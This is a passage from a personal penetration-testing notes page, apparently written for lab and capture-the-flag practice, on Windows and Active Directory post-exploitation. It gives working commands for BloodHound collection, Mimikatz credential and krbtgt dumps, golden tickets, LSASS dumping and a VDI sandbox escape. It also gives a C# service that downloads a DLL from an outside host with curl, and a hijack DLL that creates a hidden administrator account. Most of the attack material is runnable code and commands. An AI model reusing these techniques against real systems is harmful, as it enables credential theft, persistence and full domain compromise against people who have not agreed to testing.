+<pre><code>Get-NetComputer -fulldata | select operatingsystem
+</code></pre>
+<hr>
+<h3 id="bloodhound">Bloodhound</h3>
+<hr>
+<ul>
+<li>Bloodhound is a graphical interface that allows you to visually map out the network. This tool along with SharpHound which similar to PowerView takes the user, groups, trusts etc. of the network and collects them into .json files to be used inside of Bloodhound.</li>
+<li>Installing bloodhound-:</li>
+</ul>
+<pre><code class="language-bash">apt-get install bloodhound
+neo4j console #- default credentials -&gt; neo4j:neo4j
+</code></pre>
+<ul>
+<li>Starting bloodhound, I suggest you run with the latest Bloodhound <a target="_blank" rel="noopener" href="https://github.com/SpecterOps/SharpHound/releases">scripts</a></li>
+</ul>
+<pre><code>powershell -ep bypass
+Import-Module .\SharpHound.ps1    
+Invoke-Bloodhound -CollectionMethod All -Domain CONTROLLER.local -ZipFileName loot.zip
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/964f266d-97b7-4154-a62d-c4200677c289" alt="image"></p>
+<ul>
+<li>Copy to your machine</li>
+<li>Now, run <code>bloodhound</code>, creds is defualt-: <code>neo4j:neo4j</code>, the current bloodhound version requires you to change password of neo4j db.The highlighted part is the import part.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/1cffa30d-7999-4544-b33a-3e380c9f928d" alt="image"></p>
+<ul>
+<li>Drag and drop works too</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/2c882069-79c6-461e-a3ee-f7c613737d9d" alt="image"></p>
+<ul>
+<li>Bloodhound post processing <a target="_blank" rel="noopener" href="https://github.com/SpecterOps/BloodHound-Legacy/issues/724">error</a> fix.Try to delete the <code>computers.json</code> file before uploading the <code>loot.zip</code> Check analysis for queries to try-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/c0e7f122-fce4-42cc-91ff-b788418864eb" alt="image"></p>
+<hr>
+<h3 id="smb1-error-while-receiving-files">SMB1 ERROR while receiving files</h3>
+<hr>
+<ul>
+<li>Error-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5df19ea4-5a0f-46fe-bcf5-851797a90fec" alt="image"></p>
+<ul>
+<li>Ensure smb2support is specified</li>
+</ul>
+<pre><code>python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali . -smb2support
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/f3dfc4e8-af42-4883-8522-b5796938193e" alt="image"></p>
+<hr>
+<h3 id="error-you-can-t-access-this-shared-folder-because-your-organization-s-security-policies-block-unauthenticated-guest-access-these-policies-help-protect-your-pc-from-unsafe-or-malicious-devices-on-the-network">Error-:  You can't access this shared folder because your organization's security policies block unauthenticated guest access.These policies help protect your PC from unsafe or malicious devices on the network</h3>
+<hr>
+<ul>
+<li>Error-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/282a9336-1e54-42e8-ae2e-00ee8a173369" alt="image"></p>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://vtechnologies.my.site.com/support/s/article/You-can-t-access-this-shared-folder-because-your-organization-s-security-policies-block-unauthenticated-guest-access">Fix</a>-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/6b9e1c0a-8b0a-4180-ae82-c850bfd79ee2" alt="image"></p>
+<ul>
+<li>Solved-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/42516a6b-25f3-46d2-a5ea-93e7edf4bc00" alt="image"></p>
+<hr>
+<h3 id="mimikatz">Mimikatz</h3>
+<hr>
+<ul>
+<li>Mimikatz is a very popular and powerful post-exploitation tool mainly used for dumping user credentials inside of a active directory network.</li>
+<li>Run the mimikatz binary with-:</li>
+</ul>
+<pre><code class="language-powershell">.\mimikatz.exe
+</code></pre>
+<ul>
+<li><code>privilege::debug</code>-:This ensures that you're running mimikatz as an administrator; if you don't run mimikatz as an administrator, mimikatz will not run properly.It should be <code>200: ok</code>.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/54896a79-623a-4951-a043-9df9a4f75929" alt="image"></p>
+<ul>
+<li>Dump hashes with-:</li>
+</ul>
+<pre><code class="language-powershell">lsadump::lsa /patch
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/dff6ac18-1a61-4368-825f-df5457485be1" alt="image"></p>
+<ul>
+<li>Crack with hashcat-:</li>
+</ul>
+<pre><code class="language-bash">hashcat -m 1000 &lt;hash&gt; rockyou.txt
+</code></pre>
+<hr>
+<h3 id="golden-ticket">Golden Ticket</h3>
+<hr>
+<ul>
+<li>This attack dump the hash and sid of the krbtgt user. then create a golden ticket and use that golden ticket to open up a new command prompt allowing us to access any machine on the network.</li>
+<li>Dumping the hash of the user <code>Kerberos Ticket Granting Ticket</code> account, this dumps the hash and security identifier of the Kerberos Ticket Granting Ticket account allowing you to create a golden ticket.</li>
+</ul>
+<pre><code class="language-mimikatz">lsadump::lsa /inject /name:krbtgt
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/5e75de95-d792-4015-8d2e-8e70cf3fdd24" alt="image"></p>
+<ul>
+<li>Create a golden ticket with-:</li>
+</ul>
+<pre><code class="language-mimikatz">kerberos::golden /user: /domain: /sid: /krbtgt: /id:
+</code></pre>
+<ul>
+<li>Use <code>misc::cmd</code> to spawn an elevated shell-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/80c18837-d239-477f-a320-232e50afab7a" alt="image"></p>
+<hr>
+<h3 id="rdp-timeout-error-in-xfreerdp">RDP Timeout error in xfreerdp</h3>
+<hr>
+<ul>
+<li>Error-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/2950dcad-92bf-419f-a14a-c2c54d633689" alt="image"></p>
+<ul>
+<li>Increase the timeout-: <code>/timeout:60000</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/46c5b7c6-883a-432e-9e91-677b9c1187a5" alt="image"></p>
+<hr>
+<h3 id="vdi-sandbox-bypass">VDI Sandbox bypass</h3>
+<hr>
+<ul>
+<li>Printer-:</li>
+<li>Start with <code>ctrl+p</code> to print and <code>find printer</code>-:</li>
+</ul>
+<img width="927" height="650" alt="image" src="https://github.com/user-attachments/assets/a63787a8-33f0-42bb-8606-96a913ec10a0" />
+<ul>
+<li>Click on that drop down to run  <code>cmd.exe</code>-:</li>
+</ul>
+<img width="1046" height="459" alt="image" src="https://github.com/user-attachments/assets/6b753bbe-35fd-427f-99b2-0d62cb81e25d" />
+<img width="862" height="213" alt="image" src="https://github.com/user-attachments/assets/c56966c8-12fe-4ed2-804c-3be658996fc3" />
+<ul>
+<li>
+<p>Lastly run <code>explorer.exe</code> to fully access it</p>
+</li>
+<li>
+<p>Secondly, you can use <code>notepad.exe</code>, right-click to view source-:</p>
+</li>
+</ul>
+<img width="1053" height="848" alt="image" src="https://github.com/user-attachments/assets/55847d5d-5ec2-4e33-b0be-32d91de7e8c3" />
+<ul>
+<li>Then, <code>file&gt;&gt;open</code>, click all files</li>
+</ul>
+<img width="970" height="666" alt="image" src="https://github.com/user-attachments/assets/7e83aa01-45f0-4ee0-abb9-017ee97029ec" />
+<ul>
+<li>Search for <code>cmd.exe</code> or <code>powershell.exe</code> and right click to run-:</li>
+</ul>
+<img width="1047" height="702" alt="image" src="https://github.com/user-attachments/assets/1f2bf17c-2c03-4435-a088-34d3040a7a70" />
+<hr>
+<h3 id="compiling-csharp-on-victim-machine">Compiling CSHARP on victim machine</h3>
+<hr>
+<ul>
+<li>Run-:</li>
+</ul>
+<pre><code class="language-cmd">C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:DH.exe svc.cs
+</code></pre>
+<ul>
+<li>Code-:</li>
+</ul>
+<pre><code class="language-cs">// svc.cs (stage 2)
+//unquoted path
+//run with C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:DH.exe svc.cs
+copy DH.exe &quot;C:\Program Files\Darkhaven Kiosk Services\DH.exe&quot;
+using System;
+using System.Diagnostics;
+using System.ServiceProcess;
+
+public class SVC : ServiceBase {
+    protected override void OnStart(string[] args) {
+        Process.Start(&quot;cmd.exe&quot;, &quot;/c curl 10.200.62.94:8000/dhlog.dll -o C:\\DarkhavenTools\\logs\\dhlog.dll&quot;);
+        System.Threading.Thread.Sleep(3000);
+        Stop();
+    }
+    static void Main() { ServiceBase.Run(new SVC()); }
+}
+</code></pre>
+<ul>
+<li>Dll hijacking-:</li>
+</ul>
+<pre><code class="language-c">// dhlog.c
+//run x86_64-w64-mingw32-gcc -shared -o dhlog.dll dhlog.c
+#include &lt;windows.h&gt;
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        system(&quot;cmd /c net user itzvenom Password123! /add &amp;&amp; net localgroup administrators itzvenom /add&quot;);
+    }
+    return TRUE;
+}
+</code></pre>
+<hr>
+<h3 id="exploiting-seimpersonate-privilege">Exploiting SeImpersonate privilege</h3>
+<hr>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://github.com/weaselsec/GodPotato-Aggressor-Script/blob/main/GodPotato-NET4.exe">Exploit</a></li>
+</ul>
+<img width="1059" height="638" alt="image" src="https://github.com/user-attachments/assets/a4a26e05-7877-42e8-829d-8066829c5a7e" />
+<hr>
+<h3 id="exploiting-sedebug-privilege">Exploiting SeDebug privilege</h3>
+<hr>
+<ul>
+<li>SeDebugPrivilege is one of the most dangerous rights an attacker can inherit on a Windows host. It grants a user the ability to open, read, and write the memory of any process on the system — including the Local Security Authority Subsystem Service (LSASS), the process responsible for caching credentials of every user currently logged on. Once a low-privileged domain account is granted this right, the path to full domain compromise becomes short: dump LSASS, extract secrets, and pivot as an administrator — or borrow the token of any SYSTEM process on the machine and skip the credential recovery step entirely.</li>
+<li>First method, using <a target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/sysinternals/downloads/procdump">procmon.exe</a> and  <code>pypykatz</code>-:</li>
+<li>Upload it-:</li>
+</ul>
+<img width="1012" height="236" alt="image" src="https://github.com/user-attachments/assets/dab68523-e6c3-436f-b05b-02bf56d64403" />
+<ul>
+<li>Run this-:</li>
+</ul>
+<pre><code class="language-cmd">./procdump.exe -accepteula -ma lsass.exe lsass.dmp
+download lsass.dmp
+</code></pre>
+<img width="1012" height="858" alt="image" src="https://github.com/user-attachments/assets/cd419c71-dce6-4a1a-a924-6693bb29eec2" />
+<ul>
+<li>Finally with pypykatz:</li>
+</ul>
+<pre><code class="language-bash">pypykatz lsa minidump lsass.dmp
+</code></pre>
+<img width="1441" height="934" alt="image" src="https://github.com/user-attachments/assets/0a3b393b-678b-4c8b-af13-03c8e61fa876" />
+<ul>
+<li>Using mimkatz.exe-:</li>
+</ul>
+<pre><code class="language-cmd">./mimikatz.exe &quot;sekurlsa::minidump lsass.dmp&quot; &quot;sekurlsa::logonpasswords&quot; &quot;exit&quot;
+</code></pre>
+<ul>
+<li>Sedebug exploit-:</li>
+<li>Compiling it-:</li>
+</ul>
+<pre><code class="language-bash">#Compiling cpp to exe on linux
+sudo apt update
+sudo apt install g++-mingw-w64-x86-64
+#I was trying to compile sedebug for a shitty windows 2019 server
+x86_64-w64-mingw32-g++ -static -O2 -o sebug.exe sedebug.cpp
+</code></pre>
+<ul>
+<li>Find the pid for winlogon with <code>ps winlogon</code> and run <code>./sebug.exe [pid] [program and arguments]</code>-:</li>
+</ul>
+<img width="1001" height="286" alt="image" src="https://github.com/user-attachments/assets/ee526607-a33f-481b-8844-f0ce84c10b59" />
+<ul>
+<li>Reverse shell-:</li>
+</ul>
+<img width="1864" height="608" alt="image" src="https://github.com/user-attachments/assets/b0e1d2a8-3cdb-4d84-8175-1dbffbd228ea" />
+<ul>
+<li>Result-:</li>
+</ul>
+<img width="505" height="106" alt="image" src="https://github.com/user-attachments/assets/cb76f6c1-c218-42ed-bacf-3f86d716f89b" />
+<hr>
+<h3 id="running-mimikatz-with-evil-winrm">Running mimikatz with evil-winrm</h3>
+<hr>
+<ul>
+<li>Use <a target="_blank" rel="noopener" href="https://github.com/samratashok/nishang/blob/master/Gather/Invoke-Mimikatz.ps1">Invoke-Mimikatz.ps1</a></li>
+</ul>
+<pre><code class="language-cmd">Import-Module .\Invoke-Mimikatz.ps1
+Invoke-Mimikatz -Command '&quot;privilege:debug&quot;'
+</code></pre>
+<img width="1127" height="583" alt="image" src="https://github.com/user-attachments/assets/c940c753-1e7f-4da9-8665-d5dcdb0f3937" />
+<hr>
+<hr>
+
+              
+              <footer class="site-foot">
+                <span>&copy; 2027 SENSEIXENUS</span>
+                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
+              </footer>
+            </section>
+          </div>
+
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
+
+  <nav class="taskbar" aria-label="Taskbar">
+    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
+      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+    </button>
+    <span class="tb-sep" aria-hidden="true"></span>
+    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
+      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
+      <span class="task-label">File Explorer</span>
+    </button>
+
+    <div class="tray">
+      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
+        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
+        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
+      </button>
+      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
+      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
+    </div>
+  </nav>
+
+  <div class="start-menu" id="startMenu" aria-hidden="true">
+    <div class="sm-left">
+      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
+      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
+      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
+      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
+      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
+      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
+      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
+    </div>
+    <div class="sm-right">
+      <div class="sm-user">
+        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
+        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
+      </div>
+      <div class="sm-sep" aria-hidden="true"></div>
+      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
+      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
+      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
+      <div class="sm-shutdown">
+        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal" id="closeModal" aria-hidden="true">
+    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
+      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
+      <div class="dialog-body">
+        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
+        <div>
+          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
+          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
+        </div>
+      </div>
+      <div class="dialog-actions">
+        <button class="btn" type="button" data-close-modal>Cancel</button>
+        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
+    <div class="shutdown-inner">
+      <div class="spinner" aria-hidden="true"></div>
+      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
+      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
+    </div>
+  </div>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
+  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
+</body>
+</html>
